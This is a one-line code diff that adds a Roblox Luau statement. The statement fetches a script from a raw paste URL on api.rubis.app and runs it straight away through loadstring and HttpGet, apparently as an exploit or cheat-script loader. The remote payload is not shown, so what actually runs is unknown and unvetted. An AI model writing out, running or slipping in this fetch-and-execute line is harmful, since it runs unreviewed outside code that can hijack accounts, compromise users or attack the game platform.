@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/Xqm1aal5nnKHNejt/raw", true))()
